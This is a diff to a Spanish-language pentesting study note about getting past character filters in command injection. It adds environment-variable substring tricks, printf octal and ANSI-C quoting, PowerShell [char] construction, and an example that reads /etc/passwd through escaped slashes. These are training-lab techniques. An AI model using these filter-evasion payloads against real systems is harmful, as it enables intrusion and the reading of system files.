@@ -3,8 +3,8 @@ tags:
   - Web/Red-Team
   - Pentesting/Explotacion
   - Command-Injection
-Descripción: "Tras el espacio, los caracteres que más se filtran son la barra / y la contrabarra \ —imprescindibles para rutas en Linux y Windows— y los propios operadores de inyección como ;"
-Fecha de actualización: 2026-06-13
+Descripción: "Producir un carácter prohibido sin teclearlo: sub-cadena de variables de entorno, octal de printf y desplazamiento en ASCII con tr"
+Fecha de actualización: 2026-12-11
 Nota previa: "[[04 - Bypass de filtros de espacios]]"
 Nota siguiente: "[[06 - Bypass de comandos en blacklist]]"
 Area: "[[Command Injection.base|Command Injection]]"
@@ -76,6 +76,70 @@ PS C:\htb> $env:HOMEPATH[0]
 ```
 
 `Get-ChildItem Env:` (o su alias `gci env:`) lista todas las variables de entorno para localizar la que contiene el carácter buscado.
+
+# El método: localizar el carácter en una variable
+
+Buscar a ojo en `printenv` funciona una vez; a la tercera conviene automatizarlo. Este bucle recorre todas las variables de entorno e imprime la expansión exacta que produce el carácter que buscas:
+
+```bash
+TARGET='/'
+for v in $(compgen -v); do
+  val="${!v}"
+  i=0
+  while [ $i -lt ${#val} ]; do
+    [ "${val:$i:1}" = "$TARGET" ] && echo "\${$v:$i:1}"
+    i=$((i+1))
+  done
+done | head -5
+```
+
+<mark style="background: #FFB8EBA6;">`compgen -v` lista los nombres de variable y `${!v}` es la **expansión indirecta**</mark> —el valor de la variable cuyo nombre está en `$v`—, que es la pieza que hace que el bucle funcione sin `eval`. La salida es directamente la expansión que puedes pegar en el payload.
+
+Lo ejecutas en una máquina con un entorno parecido al del objetivo, no en el objetivo: las variables comunes (`PATH`, `HOME`, `PWD`, `LS_COLORS`, `IFS`) están en cualquier shell interactivo de Linux.
+
+# La tabla de atajos
+
+Para los caracteres que de verdad hacen falta, las expansiones más cortas y fiables:
+
+| Carácter | Expansión | Fuente |
+| - | - | - |
+| `/` | `${PATH:0:1}` · `${HOME:0:1}` · `${PWD:0:1}` | Las tres empiezan por `/` |
+| espacio | `${IFS}` · `$IFS$9` · `%09` | `IFS` por defecto lo contiene |
+| `;` | `${LS_COLORS:10:1}` | Presente en cualquier shell con colores |
+| `:` | `${PATH:5:1}` | Separador de rutas del `PATH` |
+| `.` | `${HOME:1:1}` no sirve → usar `$(printf '\56')` | Depende del entorno |
+| `-` | `${LS_COLORS:?}` variable → mejor `$(printf '\55')` | — |
+| Cualquiera | `$(printf '\NNN')` con el octal | <mark style="background: #FF5582A6;">Cubre los 128 caracteres ASCII</mark> |
+
+<mark style="background: #8000E1A6;">La última fila es la que conviene memorizar</mark>, porque convierte el problema de "qué variable contiene mi carácter" en una consulta a `man ascii`: es sistemática, no depende del entorno del objetivo y no requiere exploración previa.
+
+# ANSI-C quoting: la vía que casi nadie cataloga
+
+`bash` soporta una forma de cita que interpreta secuencias de escape de C, `$'...'`, y produce cualquier byte sin `printf` ni sub-shell:
+
+```shell-session
+$ echo $'\x2f'
+/
+$ echo $'\57'
+/
+$ cat $'\x2f'etc$'\x2f'passwd
+root:x:0:0:root:/root:/bin/bash
+```
+
+<mark style="background: #FFB86CA6;">Es más corto que `$(printf ...)` y evita la sub-shell</mark>, lo que importa cuando el filtro bloquea `$(` o `` ` ``. Acepta `\xHH` (hex), `\NNN` (octal) y `\uHHHH` (Unicode), y funciona también en `zsh`. En `sh` estricto (`dash`) no, así que si falla es señal de que la shell intermedia no es `bash`, lo cual ya es información útil.
+
+# La variante de PowerShell
+
+En Windows, además del indexado de variables, está la construcción del carácter por su código:
+
+```powershell-session
+PS C:\htb> [char]47                       # /
+PS C:\htb> [char]59                       # ;
+PS C:\htb> "{0}etc{0}passwd" -f [char]47  # el operador de formato
+PS C:\htb> $env:HOMEPATH[0]               # \
+```
+
+El operador `-f` es el equivalente práctico de la tabla de arriba: <mark style="background: #FFB8EBA6;">permite dejar el carácter prohibido fuera de la cadena literal</mark> y reinyectarlo al formatear, sin que aparezca nunca en el payload.
 
 # Character shifting: desplazar en ASCII
 
